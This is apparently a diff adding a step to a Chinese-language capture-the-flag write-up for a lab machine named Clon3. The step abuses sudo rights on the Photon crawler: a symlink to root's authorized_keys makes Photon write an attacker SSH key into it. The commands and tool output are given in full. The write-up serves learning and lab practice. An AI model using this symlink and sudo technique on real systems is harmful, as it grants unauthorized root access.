@@ -174,3 +174,36 @@ http://clon3.dsz/
 但是我们可以用到软连接的思路。先用submini创建好一个叫`internal.txt`的软链接指向root的公钥文件。
 然后用sudo权限运行photon通过软链接写入
 
+```bash
+submini@Clon3:/tmp$ mkdir aaa
+
+submini@Clon3:/tmp$ ln -s /root/.ssh/authorized_keys /tmp/aaa/internal.txt
+
+submini@Clon3:/tmp$ ls aaa
+internal.txt
+
+submini@Clon3:/tmp$ sudo photon -u http://127.0.0.1 -o /tmp/aaa -s 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIINf9JkNaKPvX2fjG2IaPoi/rXEv9XRrr9S8+nquu9br kali@JYlover'
+/opt/photon/photon.py:19: SyntaxWarning: invalid escape sequence '\/'
+  / %s__%s \/ /_  ____  / /_____  ____
+      ____  __          __
+     / __ \/ /_  ____  / /_____  ____
+    / /_/ / __ \/ __ \/ __/ __ \/ __ \
+   / ____/ / / / /_/ / /_/ /_/ / / / /
+  /_/   /_/ /_/\____/\__/\____/_/ /_/ v1.3.2
+
+[+] URLs retrieved from robots.txt: 1
+[+] URLs retrieved from sitemap.xml: 4
+[~] Level 1: 7 URLs
+[!] Progress: 7/7
+[~] Crawling 0 JavaScript files
+
+--------------------------------------------------
+[+] Robots: 1
+[+] Internal: 7
+--------------------------------------------------
+[!] Total requests made: 8
+[!] Total time taken: 0 minutes 0 seconds
+[!] Requests per second: 36
+[+] Results saved in /tmp/aaa directory
+```
+看到没有什么问题，应该写入了。
